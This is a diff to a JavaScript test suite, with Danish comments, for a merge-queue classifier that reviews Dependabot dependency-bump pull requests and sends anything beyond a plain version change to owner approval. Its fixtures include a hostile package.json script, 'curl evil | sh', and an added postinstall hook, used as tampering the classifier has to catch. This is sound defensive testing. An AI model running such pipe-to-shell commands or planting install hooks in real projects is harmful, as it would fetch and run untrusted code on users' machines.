@@ -1103,7 +1103,8 @@ describe('#9373 Dependabot minor/patch via toget', () => {
     committer: { login: 'web-flow' }, commit: { message, verification: { verified: true } },
   });
   const pkgPatch = (name, from, to) => `@@ -10,7 +10,7 @@\n   "dependencies": {\n-    "${name}": "^${from}",\n+    "${name}": "^${to}",\n     "zod": "^3.0.0"`;
-  const pkgJson = (name, from, to, path = 'backend/package.json') => ({ filename: path, status: 'modified', patch: pkgPatch(name, from, to) });
+  const manifest = (name, version, extra = {}) => JSON.stringify({ name: 'app', dependencies: { [name]: `^${version}` }, ...extra });
+  const pkgJson = (name, from, to, path = 'backend/package.json') => ({ filename: path, status: 'modified', patch: pkgPatch(name, from, to), pair: { before: manifest(name, from), after: manifest(name, to) } });
   const LOCK = { filename: 'backend/package-lock.json', status: 'modified' };
   const lockText = (version) => JSON.stringify({ lockfileVersion: 3, packages: {
     '': { dependencies: { express: '^5.0.0' } },
@@ -1111,13 +1112,15 @@ describe('#9373 Dependabot minor/patch via toget', () => {
   } });
   const lockPair = { before: lockText('5.1.0'), after: lockText('5.2.0') };
   const EVIDENCE = {
-    lockfiles: new Map([['backend/package-lock.json', lockPair], ['marketing/package-lock.json', lockPair]]),
+    files: new Map([['backend/package-lock.json', lockPair], ['marketing/package-lock.json', lockPair]]),
     tagShas: new Map(['v7', 'v7.2.0', 'v8.0.0'].map((tag) => [`actions/setup-node@${tag}`, '2'.repeat(40)])),
   };
   // gh.text-svar for fetchDependabotEvidence (merge-base, lockfil foer/efter, action-tag).
   const evidenceText = (args) => {
     const path = args.find((a) => a.startsWith('repos/'));
     if (/\/compare\//.test(path)) return `${'b'.repeat(40)}\n`;
+    if (/\/pulls\/200$/.test(path)) return `${depPr().headRefOid}\n`;
+    if (/\/contents\/.*package\.json\?/.test(path)) return manifest('express', /ref=b{40}$/.test(path) ? '5.1.0' : '5.2.0');
     if (/\/contents\/.*ref=b{40}$/.test(path)) return lockPair.before;
     if (/\/contents\//.test(path)) return lockPair.after;
     if (/^repos\/actions\/setup-node\/commits\//.test(path)) return `${'2'.repeat(40)}\n`;
@@ -1131,7 +1134,7 @@ describe('#9373 Dependabot minor/patch via toget', () => {
     labels: [{ name: 'dependencies' }], ...overrides,
   });
   const classify = (prOverrides, { files = [pkgJson('express', '5.1.0', '5.2.0'), LOCK], commits = [commit(meta([['express', 'minor']]))] } = {}) =>
-    dependabotClassification(depPr(prOverrides), { restFiles: [files], commits: [commits], evidence: EVIDENCE });
+    dependabotClassification(depPr(prOverrides), { restFiles: [files], commits: [commits], evidence: { ...EVIDENCE, files: new Map([...EVIDENCE.files, ...files.filter((f) => f.pair).map((f) => [f.filename, f.pair])]) } });
   const evalDep = (classification, prOverrides = {}, ctx = {}) => evaluatePr(depPr(prOverrides), {
     requiredChecks: GREEN_REQUIRED, allChecks: GREEN_ALL, classification, ownerLogin: OWNER, deploy: DEPLOYS, ...ctx,
   });
@@ -1206,13 +1209,16 @@ describe('#9373 Dependabot minor/patch via toget', () => {
     assert.equal(foreign.category, 'ejer-go');
     assert.match(foreign.reason, /fremmed fil: backend\/lib\/economy\.js/);
     assert.match(classify({}, { files: [{ ...LOCK, status: 'added' }] }).reason, /status added/);
-    const script = { filename: 'backend/package.json', status: 'modified', patch: '@@ -5 +5 @@\n-    "test": "node --test",\n+    "test": "curl evil | sh",' };
-    assert.equal(classify({}, { files: [script] }).category, 'ejer-go');
-    const scriptLine = { filename: 'backend/package.json', status: 'modified', patch: '@@ -5 +5 @@\n-    "postinstall": "true"\n+    "postinstall": "node x.js"' };
-    assert.equal(classify({}, { files: [scriptLine] }).category, 'ejer-go');
-    assert.match(classify({}, { files: [{ filename: 'backend/package.json', status: 'modified' }] }).reason, /diff mangler/);
-    const added = { filename: 'backend/package.json', status: 'modified', patch: '@@ -5 +5,2 @@\n     "express": "^5.1.0",\n+    "left-pad": "^1.0.0",' };
-    assert.equal(classify({}, { files: [added] }).category, 'ejer-go');
+    // package.json laeses som JSON: alt andet end versionen paa kendte pakker er ejer-go.
+    const before = manifest('express', '5.1.0', { version: '1.0.0', engines: { node: '24.0.0' }, scripts: { test: 'node --test' } });
+    const changed = (patch) => ({ filename: 'backend/package.json', status: 'modified', pair: { before, after: JSON.stringify({ ...JSON.parse(before), ...patch }) } });
+    for (const patch of [
+      { scripts: { test: 'curl evil | sh' } }, { scripts: { test: 'node --test', postinstall: 'node x.js' } },
+      { version: '1.1.0' }, { engines: { node: '24.1.0' } }, { overrides: { qs: '^6.1.0' } },
+      { dependencies: { express: '^5.1.0', 'left-pad': '^1.0.0' } }, { dependencies: { express: '>=5.2.0' } },
+    ]) assert.equal(classify({}, { files: [changed(patch)] }).category, 'ejer-go', JSON.stringify(patch));
+    assert.equal(classify({}, { files: [changed({ dependencies: { express: '^5.2.0' } })] }).category, 'c');
+    assert.match(classify({}, { files: [{ filename: 'backend/package.json', status: 'modified' }] }).reason, /mangler/);
     assert.equal(evalDep(foreign).eligible, false);
   });
 
@@ -1317,12 +1323,30 @@ describe('#9373 Dependabot minor/patch via toget', () => {
     const blind = `${OWNER_GO_MARKER}\nmerge-koe: EJER-GO: kraever ejer-go [Dependabot: ukendt bump eller filer ud over package*.json] (klaebende, hard rule 35)`;
     const major = `${OWNER_GO_MARKER}\nmerge-koe: EJER-GO: kraever ejer-go [Dependabot major] (klaebende, hard rule 35)`;
     const commits = [commit(meta([['express', 'minor']]))];
-    assert.equal(classifyForTrain(dep(blind), { repo: 'o/r', gh: ghFor(files, commits) }).classification.category, 'c');
-    const kept = classifyForTrain(dep(major), { repo: 'o/r', gh: ghFor(files, commits) }).classification;
+    assert.equal(classifyForTrain(dep(blind), { repo: 'o/r', ownerLogin: OWNER, gh: ghFor(files, commits) }).classification.category, 'c');
+    const kept = classifyForTrain(dep(major), { repo: 'o/r', ownerLogin: OWNER, gh: ghFor(files, commits) }).classification;
     assert.equal(kept.category, 'ejer-go');
     assert.match(kept.reason, /^klaebende/);
-    const both = depPr({ changedFiles: 2, comments: [{ body: blind }, { body: major }] });
-    assert.equal(classifyForTrain(both, { repo: 'o/r', gh: ghFor(files, commits) }).classification.category, 'ejer-go');
+    const both = depPr({ changedFiles: 2, comments: [{ author: { login: OWNER }, body: blind }, { author: { login: OWNER }, body: major }] });
+    assert.equal(classifyForTrain(both, { repo: 'o/r', ownerLogin: OWNER, gh: ghFor(files, commits) }).classification.category, 'ejer-go');
+  });
+
+  it('koeens blinde markoer slaar aldrig en roed linje fra, og fremmedes markoerer loeftes ikke', () => {
+    const body = `${OWNER_GO_MARKER}\nmerge-koe: EJER-GO: kraever ejer-go [Dependabot: ukendt bump eller filer ud over package*.json] (klaebende, hard rule 35)`;
+    const own = [{ author: { login: OWNER }, body }];
+    const run = (filename, overrides) => classifyForTrain(depPr({ changedFiles: 1, ...overrides }), {
+      repo: 'o/r', ownerLogin: OWNER, gh: ghFor([{ filename, status: 'modified', patch: wfPatch('v7.1.0', 'v7.2.0') }]),
+    }).classification;
+    assert.equal(run('.github/workflows/ci.yml', { comments: own }).category, 'c');
+    assert.match(run('.github/workflows/deploy-verify.yml', { comments: own }).reason, /release\/deploy/);
+    assert.match(run('.github/workflows/ci.yml', { comments: own, labels: [{ name: 'dependencies' }, { name: 'risk:high' }] }).reason, /risk:high/);
+    assert.match(run('.github/workflows/ci.yml', { comments: [{ author: { login: 'fremmed' }, body }] }).reason, /^klaebende/);
+  });
+
+  it('classifyForTrain: flytter hovedet sig under opslagene, er det ejer-go', () => {
+    const gh = ghFor([pkgJson('express', '5.1.0', '5.2.0'), LOCK], [commit(meta([['express', 'minor']]))]);
+    const text = (args) => (args.some((a) => /\/pulls\/200$/.test(a)) ? 'f'.repeat(40) : gh.text(args));
+    assert.equal(classifyForTrain(depPr({ changedFiles: 2 }), { repo: 'o/r', gh: { ...gh, text } }).classification, null);
   });
 
   it('risk:high-label paa en Dependabot-PR forbliver ejer-go', () => {
@@ -1335,7 +1359,7 @@ describe('#9373 Dependabot minor/patch via toget', () => {
   it('klassifikatorens blinde vinkel er stadig den tekst toget genkender (drift-vagt)', () => {
     const shared = classifyPr({ ...depPr(), files: [{ path: 'backend/package.json' }, { path: '.github/workflows/ci.yml' }] });
     assert.equal(shared.category, 'ejer-go');
-    assert.equal(dependabotBlindSpotOnly(shared, []), true);
+    assert.equal(dependabotBlindSpotOnly(shared), true);
   });
 
   it('citeret scoped navn i metadata (sikkerhedsopdatering) udledes korrekt', () => {
